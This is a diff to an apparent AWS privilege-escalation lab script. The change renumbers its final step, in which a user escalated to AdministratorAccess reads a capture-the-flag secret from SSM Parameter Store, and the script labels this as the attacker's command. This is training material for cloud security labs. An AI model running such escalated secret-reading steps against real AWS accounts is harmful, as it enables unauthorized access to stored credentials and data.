@@ -386,14 +386,13 @@ else
 fi
 echo ""
 
-echo -e "${YELLOW}Step 12: Escalation is proven by the CTF flag capture step (below)${NC}"
 echo ""
 
-# [EXPLOIT] Step 13: Capture the CTF flag
+# [EXPLOIT] Step 12: Capture the CTF flag
 # The starting user now has AdministratorAccess attached, which grants ssm:GetParameter
 # implicitly. Use those credentials to read the scenario flag from SSM Parameter Store.
 use_starting_user_creds
-echo -e "${YELLOW}Step 13: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 12: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/ecs-008-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
